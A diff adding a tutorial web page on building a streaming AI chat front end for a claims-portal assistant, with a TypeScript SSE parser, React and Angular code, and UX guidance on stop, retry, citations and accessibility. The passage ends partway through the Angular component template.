@@ -1,0 +1,873 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Building an AI Front End · AI Engineering for .NET Developers · Exec Recall</title>
+  <meta name="description" content="How to build the chat experience for the Claims Assistant in the Claims Portal: streaming answers token by token, stop and retry, citations that open the…">
+  <link rel="canonical" href="https://execrecall.vercel.app/ai/building-an-ai-front-end/">
+  <meta property="og:type" content="article">
+  <meta property="og:site_name" content="Exec Recall">
+  <meta property="og:title" content="Building an AI Front End · AI Engineering for .NET Developers · Exec Recall">
+  <meta property="og:description" content="How to build the chat experience for the Claims Assistant in the Claims Portal: streaming answers token by token, stop and retry, citations that open the…">
+  <meta property="og:url" content="https://execrecall.vercel.app/ai/building-an-ai-front-end/">
+  <meta property="og:locale" content="en_US">
+  <meta name="twitter:card" content="summary">
+  <meta name="twitter:title" content="Building an AI Front End · AI Engineering for .NET Developers · Exec Recall">
+  <meta name="twitter:description" content="How to build the chat experience for the Claims Assistant in the Claims Portal: streaming answers token by token, stop and retry, citations that open the…">
+  <meta name="author" content="Rohit R">
+  <meta property="article:modified_time" content="2026-12-10">
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://execrecall.vercel.app/"},{"@type":"ListItem","position":2,"name":"AI Engineering for .NET Developers","item":"https://execrecall.vercel.app/ai/"},{"@type":"ListItem","position":3,"name":"Building an AI Front End","item":"https://execrecall.vercel.app/ai/building-an-ai-front-end/"}]}</script>
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"Building an AI Front End","description":"How to build the chat experience for the Claims Assistant in the Claims Portal: streaming answers token by token, stop and retry, citations that open the…","url":"https://execrecall.vercel.app/ai/building-an-ai-front-end/","dateModified":"2026-12-10","inLanguage":"en","isPartOf":{"@type":"WebSite","name":"Exec Recall","url":"https://execrecall.vercel.app/"},"author":{"@type":"Person","name":"Rohit R"}}</script>
+  <meta name="er-root" content="../../">
+  <meta name="theme-color" content="#7c3aed">
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><rect width='32' height='32' rx='8' fill='%236366f1'/><text x='16' y='22' font-size='16' font-family='Arial' font-weight='700' fill='white' text-anchor='middle'>ER</text></svg>">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
+  <link id="hljs-theme" rel="stylesheet" href="../../assets/vendor/hljs-light.css">
+  <link rel="stylesheet" href="../../assets/style.css">
+  <script>
+    // apply saved theme before paint
+    try { if ((localStorage.getItem("tn-theme") || (matchMedia("(prefers-color-scheme: dark)").matches ? "dark" : "light")) === "dark") document.documentElement.dataset.theme = "dark"; } catch (e) {}
+  </script>
+  <script>
+    // Vercel Web Analytics (https://vercel.com/docs/analytics/quickstart); only loads on the live https site
+    window.va = window.va || function () { (window.vaq = window.vaq || []).push(arguments); };
+    if (location.protocol === "https:" && !/^(localhost|127.0.0.1)$/.test(location.hostname)) {
+      var va = document.createElement("script"); va.defer = true; va.src = "/_vercel/insights/script.js"; document.head.appendChild(va);
+    }
+  </script>
+</head>
+<body>
+  <header class="topbar">
+    <button class="icon-btn menu-btn" id="menuBtn" aria-label="Toggle menu">
+      <svg viewBox="0 0 24 24" width="20" height="20"><path d="M3 6h18M3 12h18M3 18h18" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+    </button>
+    <a href="../../" class="brand"><span class="brand-logo">ER</span><span class="brand-name" id="brandName">Exec Recall</span></a>
+    <nav class="tech-tabs" id="techTabs"><a class="tech-tab" href="../../csharp/">C# &amp; .NET</a><a class="tech-tab" href="../../sql/">SQL Server</a><a class="tech-tab" href="../../webapi/">Web API</a><a class="tech-tab" href="../../efcore/">EF Core</a><a class="tech-tab" href="../../design-patterns/">Patterns</a><a class="tech-tab" href="../../dsa/">DSA</a><a class="tech-tab" href="../../system-design/">System Design</a><a class="tech-tab" href="../../security/">Security</a><a class="tech-tab" href="../../azure/">Azure</a><a class="tech-tab active" href="../../ai/">AI</a><a class="tech-tab" href="../../javascript/">JS</a><a class="tech-tab" href="../../react/">React</a><a class="tech-tab" href="../../angular/">Angular</a><a class="tech-tab" href="../../projects/">Projects</a></nav>
+    <button class="search-trigger" id="searchBtn" aria-label="Search notes (Ctrl K)" title="Search notes (Ctrl K)">
+      <svg viewBox="0 0 24 24" width="16" height="16"><circle cx="11" cy="11" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path d="m20 20-3.5-3.5" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+      <span>Search notes</span><kbd>Ctrl K</kbd>
+    </button>
+    <a class="icon-btn gh-link" href="https://github.com/rohit-rambade/exec-recall" target="_blank" rel="noopener" aria-label="Contribute on GitHub" title="Contribute on GitHub"><svg viewBox="0 0 16 16" width="18" height="18" aria-hidden="true"><path fill="currentColor" d="M8 0C3.58 0 0 3.58 0 8c0 3.54 2.29 6.53 5.47 7.59.4.07.55-.17.55-.38 0-.19-.01-.82-.01-1.49-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82.64-.18 1.32-.27 2-.27.68 0 1.36.09 2 .27 1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48 0 1.07-.01 1.93-.01 2.2 0 .21.15.46.55.38A8.013 8.013 0 0016 8c0-4.42-3.58-8-8-8z"/></svg></a>
+    <button class="icon-btn" id="themeBtn" aria-label="Toggle theme">
+      <svg class="sun" viewBox="0 0 24 24" width="18" height="18"><circle cx="12" cy="12" r="4" fill="currentColor"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+      <svg class="moon" viewBox="0 0 24 24" width="18" height="18"><path d="M21 12.8A9 9 0 1 1 11.2 3a7 7 0 0 0 9.8 9.8z" fill="currentColor"/></svg>
+    </button>
+  </header>
+
+  <div class="layout">
+    <aside class="sidebar" id="sidebar"><div class="side-head"><span class="tech-icon">AI</span><span><h3>AI Engineering for .NET Developers</h3></span></div>
+      <ul class="side-list"><li><a href="../../ai/the-ai-engineer-roadmap-for-dotnet-developers/"><span>The AI Engineer Roadmap for .NET Developers</span></a></li><li><a href="../../ai/ai-ml-deep-learning-and-llms-explained-simply/"><span>AI, ML, Deep Learning &amp; LLMs Explained Simply</span></a></li><li><a href="../../ai/how-llms-work-developers-view/"><span>How LLMs Work (Developer&#39;s View)</span></a></li><li><a href="../../ai/setting-up-keys-models-and-local-ai/"><span>Setting Up: Keys, Models &amp; Local AI</span></a></li><li><a href="../../ai/your-first-chat-app-with-microsoft-extensions-ai/"><span>Your First Chat App with Microsoft.Extensions.AI</span></a></li><li><a href="../../ai/prompt-engineering-fundamentals/"><span>Prompt Engineering Fundamentals</span></a></li><li><a href="../../ai/structured-output/"><span>Structured Output</span></a></li><li><a href="../../ai/adding-ai-to-an-aspnet-core-api/"><span>Adding AI to an ASP.NET Core API</span></a></li><li><a href="../../ai/embeddings-and-semantic-search/"><span>Embeddings &amp; Semantic Search</span></a></li><li><a href="../../ai/vector-databases/"><span>Vector Databases</span></a></li><li><a href="../../ai/retrieval-augmented-generation-rag/"><span>Retrieval-Augmented Generation (RAG)</span></a></li><li><a href="../../ai/better-rag/"><span>Better RAG</span></a></li><li><a href="../../ai/working-with-documents/"><span>Working with Documents</span></a></li><li><a href="../../ai/function-calling-tools/"><span>Function Calling (Tools)</span></a></li><li><a href="../../ai/model-context-protocol-mcp/"><span>Model Context Protocol (MCP)</span></a></li><li><a href="../../ai/ai-agents-explained/"><span>AI Agents Explained</span></a></li><li><a href="../../ai/building-agents-in-dotnet/"><span>Building Agents in .NET</span></a></li><li><a href="../../ai/multi-agent-workflows-and-orchestration/"><span>Multi-Agent Workflows &amp; Orchestration</span></a></li><li><a href="../../ai/memory-and-conversation-state/"><span>Memory &amp; Conversation State</span></a></li><li><a href="../../ai/evaluating-ai-apps/"><span>Evaluating AI Apps</span></a></li><li><a href="../../ai/ai-safety-and-security/"><span>AI Safety &amp; Security</span></a></li><li><a href="../../ai/responsible-ai-and-privacy/"><span>Responsible AI &amp; Privacy</span></a></li><li><a href="../../ai/cost-latency-and-performance/"><span>Cost, Latency &amp; Performance</span></a></li><li><a href="../../ai/observability-for-ai-apps/"><span>Observability for AI Apps</span></a></li><li><a href="../../ai/deploying-ai-apps-to-azure/"><span>Deploying AI Apps to Azure</span></a></li><li><a href="../../ai/building-an-ai-front-end/" class="active"><span>Building an AI Front End</span></a></li><li><a href="../../ai/running-models-locally-and-small-models/"><span>Running Models Locally &amp; Small Models</span></a></li><li><a href="../../ai/classic-machine-learning-with-mldotnet/"><span>Classic Machine Learning with ML.NET</span></a></li><li><a href="../../ai/fine-tuning-vs-rag-vs-prompting/"><span>Fine-Tuning vs RAG vs Prompting</span></a></li><li><a href="../../ai/multimodal-ai/"><span>Multimodal AI</span></a></li><li><a href="../../ai/ai-coding-assistants-for-dotnet-developers/"><span>AI Coding Assistants for .NET Developers</span></a></li><li><a href="../../ai/capstone-claims-assistant-end-to-end/"><span>Capstone: Claims Assistant End to End</span></a></li><li><a href="../../ai/portfolio-projects-and-next-steps/"><span>Portfolio Projects &amp; Next Steps</span></a></li><li><a href="../../ai/ai-engineer-interview-questions/"><span>AI Engineer Interview Questions</span></a></li></ul></aside>
+    <div class="main-col">
+      <main class="main" id="main"><div class="article"><div class="crumbs"><a href="../../">Home</a><span>/</span><a href="../../ai/">AI Engineering for .NET Developers</a><span>/</span><span>Building an AI Front End</span></div>
+          <article class="md" id="md"><h1>Building an AI Front End</h1>
+<p>How to build the chat experience for the Claims Assistant in the Claims Portal: streaming answers token by token, stop and retry, citations that open the policy page, tool activity, error and rate-limit states, safe Markdown, accessibility and testing, with working code for React, Angular and Blazor.</p>
+<p><strong>What you&#39;ll learn</strong></p>
+<ul>
+<li>The UX patterns users expect from an AI chat (and why each exists)</li>
+<li>Consuming a streaming Server-Sent Events (SSE) endpoint with <code>fetch</code> and a stream reader in React and Angular, and with <code>HttpClient</code> in Blazor</li>
+<li>Rendering model output as Markdown <strong>safely</strong></li>
+<li>Showing citations, tool activity (&quot;Looking up claim 1002…&quot;), errors and rate limits</li>
+<li>Accessibility (<code>aria-live</code>), keyboard support, mobile layout, saving conversations and testing the UI</li>
+</ul>
+<p><strong>Prerequisites:</strong> &quot;Adding AI to an ASP.NET Core API&quot; (the streaming endpoint this page consumes), &quot;Retrieval-Augmented Generation (RAG)&quot; (citations) and &quot;Function Calling (Tools)&quot;. Familiarity with React or Angular from the site&#39;s front-end sections helps.</p>
+<h2>1. Chat UX Basics</h2>
+<p>A chat UI looks simple, but users of ChatGPT-style apps now expect a set of behaviours. Each one solves a real problem:</p>
+<table>
+<thead>
+<tr>
+<th>Feature</th>
+<th>Problem it solves</th>
+<th>Claims Portal note</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Streaming text</strong></td>
+<td>A full answer can take 5–20 seconds; showing words as they arrive makes it feel fast</td>
+<td>Answers appear word by word</td>
+</tr>
+<tr>
+<td><strong>Typing indicator</strong></td>
+<td>Users need to know the system is working before the first word arrives</td>
+<td>Animated dots until first token</td>
+</tr>
+<tr>
+<td><strong>Stop button</strong></td>
+<td>Lets the user cancel a long or wrong answer (and stop paying for tokens)</td>
+<td>Aborts the HTTP request</td>
+</tr>
+<tr>
+<td><strong>Retry</strong></td>
+<td>Models are non-deterministic; a second try may be better. Also recovers from network errors</td>
+<td>Re-sends the last user message</td>
+</tr>
+<tr>
+<td><strong>Edit last message</strong></td>
+<td>Fix a typo without starting over</td>
+<td>Replaces the last turn and re-asks</td>
+</tr>
+<tr>
+<td><strong>Copy</strong></td>
+<td>Officers paste answers into review notes</td>
+<td>Copies the Markdown or plain text</td>
+</tr>
+<tr>
+<td><strong>Citations as chips</strong></td>
+<td>Users must verify where an answer came from</td>
+<td>&quot;Gold Policy §4.2&quot; chip opens the policy page</td>
+</tr>
+<tr>
+<td><strong>Feedback (thumbs up/down)</strong></td>
+<td>Gives you evaluation data from real use</td>
+<td>Stored with the trace ID (see &quot;Observability for AI Apps&quot;)</td>
+</tr>
+<tr>
+<td><strong>&quot;AI-generated&quot; label</strong></td>
+<td>Honesty and compliance; officers must know it&#39;s a draft</td>
+<td>Label every assistant message</td>
+</tr>
+</tbody></table>
+<p><strong>Rule for the Claims Portal:</strong> the assistant drafts and explains; the officer decides. The UI must never present an AI message as a decision, and there is no &quot;Approve&quot; button inside the chat.</p>
+<h2>2. The Streaming Endpoint We Consume</h2>
+<p>From &quot;Adding AI to an ASP.NET Core API&quot;, the API exposes <code>POST /api/assistant/chat/stream</code> which returns <strong>Server-Sent Events (SSE)</strong>: a long-lived HTTP response with content type <code>text/event-stream</code> where the server writes small text events as they become available.</p>
+<p><strong>Analogy:</strong> a normal HTTP response is a letter delivered when complete; SSE is a phone call where the other side keeps talking until they hang up.</p>
+<p>For this page we assume the API sends typed JSON events, one per <code>data:</code> line:</p>
+<pre><code class="language-text">event: delta
+data: {&quot;text&quot;:&quot;Cataract surgery is &quot;}
+
+event: delta
+data: {&quot;text&quot;:&quot;covered under the Gold policy&quot;}
+
+event: tool
+data: {&quot;name&quot;:&quot;GetClaimStatus&quot;,&quot;status&quot;:&quot;started&quot;,&quot;label&quot;:&quot;Looking up claim 1002&quot;}
+
+event: citation
+data: {&quot;id&quot;:&quot;gold-4.2&quot;,&quot;title&quot;:&quot;Gold Policy §4.2 Eye procedures&quot;,&quot;url&quot;:&quot;/policies/gold#4.2&quot;}
+
+event: done
+data: {&quot;traceId&quot;:&quot;00-4bf9...&quot;,&quot;usage&quot;:{&quot;input&quot;:812,&quot;output&quot;:143}}
+</code></pre>
+<p>A matching minimal server sketch (see the earlier page for the full version):</p>
+<pre><code class="language-csharp">app.MapPost(&quot;/api/assistant/chat/stream&quot;, async (ChatRequest req, IChatClient chat, HttpContext http, CancellationToken ct) =&gt;
+{
+    http.Response.ContentType = &quot;text/event-stream&quot;;
+    http.Response.Headers.CacheControl = &quot;no-cache&quot;;
+
+    await foreach (var update in chat.GetStreamingResponseAsync(req.ToMessages(), cancellationToken: ct))
+    {
+        if (!string.IsNullOrEmpty(update.Text))
+        {
+            var json = JsonSerializer.Serialize(new { text = update.Text });
+            await http.Response.WriteAsync($&quot;event: delta\ndata: {json}\n\n&quot;, ct);
+            await http.Response.Body.FlushAsync(ct);
+        }
+    }
+    await http.Response.WriteAsync(&quot;event: done\ndata: {}\n\n&quot;, ct);
+});
+</code></pre>
+<p><strong>Why not the browser&#39;s <code>EventSource</code>?</strong> <code>EventSource</code> only supports GET and can&#39;t send a JSON body or an <code>Authorization</code> header. We need POST with the conversation and a bearer token, so we use <code>fetch</code> and read the response body as a stream.</p>
+<h2>3. A Reusable SSE Parser (TypeScript)</h2>
+<p>Both React and Angular use the same small parser. It reads bytes, decodes to text, splits on the blank line that ends each event, and yields <code>{ event, data }</code>.</p>
+<pre><code class="language-ts">// sse.ts
+export interface SseEvent { event: string; data: string; }
+
+export async function* readSse(response: Response, signal?: AbortSignal): AsyncGenerator&lt;SseEvent&gt; {
+  if (!response.body) throw new Error(&#39;No response body&#39;);
+  const reader = response.body.getReader();
+  const decoder = new TextDecoder();
+  let buffer = &#39;&#39;;
+
+  try {
+    while (true) {
+      if (signal?.aborted) return;
+      const { value, done } = await reader.read();
+      if (done) break;
+      buffer += decoder.decode(value, { stream: true });
+
+      let sep: number;
+      while ((sep = buffer.indexOf(&#39;\n\n&#39;)) &gt;= 0) {   // one event ends with a blank line
+        const raw = buffer.slice(0, sep);
+        buffer = buffer.slice(sep + 2);
+        let event = &#39;message&#39;;
+        const dataLines: string[] = [];
+        for (const line of raw.split(&#39;\n&#39;)) {
+          if (line.startsWith(&#39;event:&#39;)) event = line.slice(6).trim();
+          else if (line.startsWith(&#39;data:&#39;)) dataLines.push(line.slice(5).trimStart());
+        }
+        yield { event, data: dataLines.join(&#39;\n&#39;) };
+      }
+    }
+  } finally {
+    reader.releaseLock();
+  }
+}
+</code></pre>
+<p><strong>Why buffer?</strong> Network chunks don&#39;t line up with events. One chunk may hold half an event or three events. The buffer collects text until a full event (ending <code>\n\n</code>) is present.</p>
+<p><strong>Shared types:</strong></p>
+<pre><code class="language-ts">// chat-types.ts
+export type Role = &#39;user&#39; | &#39;assistant&#39;;
+export interface Citation { id: string; title: string; url: string; }
+export interface ToolActivity { name: string; status: &#39;started&#39; | &#39;finished&#39;; label: string; }
+export interface ChatMessage {
+  id: string;
+  role: Role;
+  content: string;
+  citations: Citation[];
+  tools: ToolActivity[];
+  status: &#39;streaming&#39; | &#39;done&#39; | &#39;stopped&#39; | &#39;error&#39;;
+  error?: string;
+  traceId?: string;
+}
+</code></pre>
+<h2>4. React: A Streaming Chat Hook and Component</h2>
+<pre><code class="language-bash">npm install react-markdown rehype-sanitize
+</code></pre>
+<pre><code class="language-tsx">// useChat.ts
+import { useCallback, useRef, useState } from &#39;react&#39;;
+import { readSse } from &#39;./sse&#39;;
+import type { ChatMessage } from &#39;./chat-types&#39;;
+
+export function useChat(getToken: () =&gt; Promise&lt;string&gt;) {
+  const [messages, setMessages] = useState&lt;ChatMessage[]&gt;([]);
+  const [busy, setBusy] = useState(false);
+  const abortRef = useRef&lt;AbortController | null&gt;(null);
+
+  const update = (id: string, fn: (m: ChatMessage) =&gt; ChatMessage) =&gt;
+    setMessages(ms =&gt; ms.map(m =&gt; (m.id === id ? fn(m) : m)));
+
+  const send = useCallback(async (text: string, history: ChatMessage[]) =&gt; {
+    const user: ChatMessage = { id: crypto.randomUUID(), role: &#39;user&#39;, content: text,
+      citations: [], tools: [], status: &#39;done&#39; };
+    const bot: ChatMessage = { id: crypto.randomUUID(), role: &#39;assistant&#39;, content: &#39;&#39;,
+      citations: [], tools: [], status: &#39;streaming&#39; };
+    setMessages([...history, user, bot]);
+    setBusy(true);
+
+    const controller = new AbortController();
+    abortRef.current = controller;
+
+    try {
+      const res = await fetch(&#39;/api/assistant/chat/stream&#39;, {
+        method: &#39;POST&#39;,
+        headers: { &#39;Content-Type&#39;: &#39;application/json&#39;, Authorization: `Bearer ${await getToken()}` },
+        body: JSON.stringify({
+          messages: [...history, user].map(m =&gt; ({ role: m.role, content: m.content })),
+        }),
+        signal: controller.signal,
+      });
+
+      if (res.status === 429) {
+        const wait = res.headers.get(&#39;Retry-After&#39;) ?? &#39;a few&#39;;
+        throw new Error(`The assistant is busy. Please try again in ${wait} seconds.`);
+      }
+      if (!res.ok) throw new Error(`Request failed (${res.status}).`);
+
+      for await (const ev of readSse(res, controller.signal)) {
+        const data = JSON.parse(ev.data || &#39;{}&#39;);
+        switch (ev.event) {
+          case &#39;delta&#39;:
+            update(bot.id, m =&gt; ({ ...m, content: m.content + data.text }));
+            break;
+          case &#39;tool&#39;:
+            update(bot.id, m =&gt; ({ ...m, tools: [...m.tools.filter(t =&gt; t.name !== data.name), data] }));
+            break;
+          case &#39;citation&#39;:
+            update(bot.id, m =&gt; ({ ...m, citations: [...m.citations, data] }));
+            break;
+          case &#39;error&#39;:
+            throw new Error(data.message ?? &#39;The assistant hit an error.&#39;);
+          case &#39;done&#39;:
+            update(bot.id, m =&gt; ({ ...m, status: &#39;done&#39;, traceId: data.traceId }));
+            break;
+        }
+      }
+    } catch (err) {
+      if (controller.signal.aborted) {
+        update(bot.id, m =&gt; ({ ...m, status: &#39;stopped&#39; }));
+      } else {
+        update(bot.id, m =&gt; ({ ...m, status: &#39;error&#39;, error: (err as Error).message }));
+      }
+    } finally {
+      setBusy(false);
+      abortRef.current = null;
+    }
+  }, [getToken]);
+
+  const stop = () =&gt; abortRef.current?.abort();
+
+  const retry = () =&gt; {
+    const lastUser = [...messages].reverse().find(m =&gt; m.role === &#39;user&#39;);
+    if (!lastUser) return;
+    const idx = messages.indexOf(lastUser);
+    send(lastUser.content, messages.slice(0, idx));   // drop the failed answer and re-ask
+  };
+
+  const editLast = (newText: string) =&gt; {
+    const idx = messages.map(m =&gt; m.role).lastIndexOf(&#39;user&#39;);
+    if (idx &gt;= 0) send(newText, messages.slice(0, idx));
+  };
+
+  return { messages, busy, send: (t: string) =&gt; send(t, messages), stop, retry, editLast };
+}
+</code></pre>
+<pre><code class="language-tsx">// AssistantChat.tsx
+import { useState } from &#39;react&#39;;
+import ReactMarkdown from &#39;react-markdown&#39;;
+import rehypeSanitize from &#39;rehype-sanitize&#39;;
+import { useChat } from &#39;./useChat&#39;;
+import type { ChatMessage } from &#39;./chat-types&#39;;
+
+export function AssistantChat({ getToken, onOpenCitation }:
+  { getToken: () =&gt; Promise&lt;string&gt;; onOpenCitation: (url: string) =&gt; void }) {
+  const { messages, busy, send, stop, retry } = useChat(getToken);
+  const [input, setInput] = useState(&#39;&#39;);
+
+  const submit = (e: React.FormEvent) =&gt; {
+    e.preventDefault();
+    if (!input.trim() || busy) return;
+    send(input.trim());
+    setInput(&#39;&#39;);
+  };
+
+  return (
+    &lt;section className=&quot;chat&quot; aria-label=&quot;Claims Assistant&quot;&gt;
+      &lt;ol className=&quot;chat-log&quot;&gt;
+        {messages.map(m =&gt; &lt;MessageView key={m.id} m={m} onRetry={retry} onOpenCitation={onOpenCitation} /&gt;)}
+      &lt;/ol&gt;
+
+      {/* Screen readers hear status changes, not every token */}
+      &lt;div className=&quot;sr-only&quot; aria-live=&quot;polite&quot;&gt;
+        {busy ? &#39;Assistant is responding&#39; : messages.at(-1)?.status === &#39;done&#39; ? &#39;Response complete&#39; : &#39;&#39;}
+      &lt;/div&gt;
+
+      &lt;form onSubmit={submit} className=&quot;chat-input&quot;&gt;
+        &lt;label htmlFor=&quot;q&quot; className=&quot;sr-only&quot;&gt;Ask about a policy or claim&lt;/label&gt;
+        &lt;textarea id=&quot;q&quot; value={input} rows={2}
+          onChange={e =&gt; setInput(e.target.value)}
+          onKeyDown={e =&gt; { if (e.key === &#39;Enter&#39; &amp;&amp; !e.shiftKey) submit(e); }}
+          placeholder=&quot;e.g. Is cataract surgery covered under the Gold policy?&quot; /&gt;
+        {busy
+          ? &lt;button type=&quot;button&quot; onClick={stop}&gt;Stop&lt;/button&gt;
+          : &lt;button type=&quot;submit&quot; disabled={!input.trim()}&gt;Send&lt;/button&gt;}
+      &lt;/form&gt;
+    &lt;/section&gt;
+  );
+}
+
+function MessageView({ m, onRetry, onOpenCitation }:
+  { m: ChatMessage; onRetry: () =&gt; void; onOpenCitation: (url: string) =&gt; void }) {
+  return (
+    &lt;li className={`msg msg-${m.role}`}&gt;
+      {m.role === &#39;assistant&#39; &amp;&amp; &lt;span className=&quot;ai-label&quot;&gt;AI-generated draft&lt;/span&gt;}
+
+      {m.tools.map(t =&gt; (
+        &lt;p key={t.name} className=&quot;tool-activity&quot;&gt;
+          {t.status === &#39;started&#39; ? `${t.label}…` : `Done: ${t.label}`}
+        &lt;/p&gt;
+      ))}
+
+      {m.status === &#39;streaming&#39; &amp;&amp; !m.content &amp;&amp; &lt;span className=&quot;typing&quot; aria-hidden=&quot;true&quot;&gt;●●●&lt;/span&gt;}
+
+      &lt;ReactMarkdown rehypePlugins={[rehypeSanitize]}&gt;{m.content}&lt;/ReactMarkdown&gt;
+
+      {m.citations.length &gt; 0 &amp;&amp; (
+        &lt;div className=&quot;citations&quot; aria-label=&quot;Sources&quot;&gt;
+          {m.citations.map(c =&gt; (
+            &lt;button key={c.id} className=&quot;chip&quot; onClick={() =&gt; onOpenCitation(c.url)}&gt;{c.title}&lt;/button&gt;
+          ))}
+        &lt;/div&gt;
+      )}
+
+      {m.status === &#39;stopped&#39; &amp;&amp; &lt;p className=&quot;note&quot;&gt;Stopped.&lt;/p&gt;}
+      {m.status === &#39;error&#39; &amp;&amp; (
+        &lt;p role=&quot;alert&quot; className=&quot;error&quot;&gt;{m.error} &lt;button onClick={onRetry}&gt;Retry&lt;/button&gt;&lt;/p&gt;
+      )}
+      {m.role === &#39;assistant&#39; &amp;&amp; m.status === &#39;done&#39; &amp;&amp; (
+        &lt;div className=&quot;msg-actions&quot;&gt;
+          &lt;button onClick={() =&gt; navigator.clipboard.writeText(m.content)}&gt;Copy&lt;/button&gt;
+          &lt;FeedbackButtons traceId={m.traceId} /&gt;
+        &lt;/div&gt;
+      )}
+    &lt;/li&gt;
+  );
+}
+
+function FeedbackButtons({ traceId }: { traceId?: string }) {
+  const sendFeedback = (score: 1 | -1) =&gt;
+    fetch(&#39;/api/assistant/feedback&#39;, {
+      method: &#39;POST&#39;, headers: { &#39;Content-Type&#39;: &#39;application/json&#39; },
+      body: JSON.stringify({ traceId, score }),
+    });
+  return (
+    &lt;&gt;
+      &lt;button onClick={() =&gt; sendFeedback(1)}&gt;Helpful&lt;/button&gt;
+      &lt;button onClick={() =&gt; sendFeedback(-1)}&gt;Not helpful&lt;/button&gt;
+    &lt;/&gt;
+  );
+}
+</code></pre>
+<p><strong>Performance note:</strong> updating state on every token re-renders the message. For long answers, batch updates (append to a ref and flush every 50 ms with <code>requestAnimationFrame</code>) so the UI stays smooth.</p>
+<h2>5. Angular: A Signals-Based Chat Service</h2>
+<p>The same logic as an Angular service using <strong>signals</strong> (Angular&#39;s reactive state primitive). We use <code>fetch</code> rather than <code>HttpClient</code> because <code>HttpClient</code> buffers text responses; <code>fetch</code> gives us the stream directly. If you need your interceptors (auth headers), get the token from your auth service as shown.</p>
+<pre><code class="language-ts">// assistant-chat.service.ts
+import { Injectable, computed, inject, signal } from &#39;@angular/core&#39;;
+import { readSse } from &#39;./sse&#39;;
+import type { ChatMessage } from &#39;./chat-types&#39;;
+import { AuthService } from &#39;../auth/auth.service&#39;;
+
+@Injectable({ providedIn: &#39;root&#39; })
+export class AssistantChatService {
+  private auth = inject(AuthService);
+  private abort?: AbortController;
+
+  readonly messages = signal&lt;ChatMessage[]&gt;([]);
+  readonly busy = signal(false);
+  readonly lastStatus = computed(() =&gt; this.messages().at(-1)?.status);
+
+  private patch(id: string, fn: (m: ChatMessage) =&gt; ChatMessage) {
+    this.messages.update(ms =&gt; ms.map(m =&gt; (m.id === id ? fn(m) : m)));
+  }
+
+  async send(text: string, history = this.messages()) {
+    const user: ChatMessage = { id: crypto.randomUUID(), role: &#39;user&#39;, content: text,
+      citations: [], tools: [], status: &#39;done&#39; };
+    const bot: ChatMessage = { id: crypto.randomUUID(), role: &#39;assistant&#39;, content: &#39;&#39;,
+      citations: [], tools: [], status: &#39;streaming&#39; };
+    this.messages.set([...history, user, bot]);
+    this.busy.set(true);
+    this.abort = new AbortController();
+
+    try {
+      const res = await fetch(&#39;/api/assistant/chat/stream&#39;, {
+        method: &#39;POST&#39;,
+        headers: { &#39;Content-Type&#39;: &#39;application/json&#39;,
+                   Authorization: `Bearer ${await this.auth.getAccessToken()}` },
+        body: JSON.stringify({ messages: [...history, user].map(m =&gt; ({ role: m.role, content: m.content })) }),
+        signal: this.abort.signal,
+      });
+      if (res.status === 429) throw new Error(&#39;The assistant is busy. Please try again shortly.&#39;);
+      if (!res.ok) throw new Error(`Request failed (${res.status}).`);
+
+      for await (const ev of readSse(res, this.abort.signal)) {
+        const data = JSON.parse(ev.data || &#39;{}&#39;);
+        if (ev.event === &#39;delta&#39;) this.patch(bot.id, m =&gt; ({ ...m, content: m.content + data.text }));
+        else if (ev.event === &#39;tool&#39;) this.patch(bot.id, m =&gt; ({ ...m, tools: [...m.tools.filter(t =&gt; t.name !== data.name), data] }));
+        else if (ev.event === &#39;citation&#39;) this.patch(bot.id, m =&gt; ({ ...m, citations: [...m.citations, data] }));
+        else if (ev.event === &#39;error&#39;) throw new Error(data.message);
+        else if (ev.event === &#39;done&#39;) this.patch(bot.id, m =&gt; ({ ...m, status: &#39;done&#39;, traceId: data.traceId }));
+      }
+    } catch (e) {
+      const stopped = this.abort?.signal.aborted;
+      this.patch(bot.id, m =&gt; ({ ...m, status: stopped ? &#39;stopped&#39; : &#39;error&#39;,
+                                  error: stopped ? undefined : (e as Error).message }));
+    } finally {
+      this.busy.set(false);
+    }
+  }
+
+  stop() { this.abort?.abort(); }
+
+  retry() {
+    const ms = this.messages();
+    const idx = ms.map(m =&gt; m.role).lastIndexOf(&#39;user&#39;);
+    if (idx &gt;= 0) this.send(ms[idx].content, ms.slice(0, idx));
+  }
+}
+</code></pre>
+<pre><code class="language-ts">// assistant-chat.component.ts
+import { Component, inject, signal } from &#39;@angular/core&#39;;
+import { FormsModule } from &#39;@angular/forms&#39;;
+import { MarkdownPipe } from &#39;./markdown.pipe&#39;;
+import { AssistantChatService } from &#39;./assistant-chat.service&#39;;
+
+@Component({
+  selector: &#39;app-assistant-chat&#39;,
+  standalone: true,
+  imports: [FormsModule, MarkdownPipe],
+  template: `
+    &lt;section aria-label=&quot;Claims Assistant&quot;&gt;
+      &lt;ol class=&quot;chat-log&quot;&gt;
+        @for (m of chat.messages(); track m.id) {
+          &lt;li [class]=&quot;&#39;msg msg-&#39; + m.role&quot;&gt;
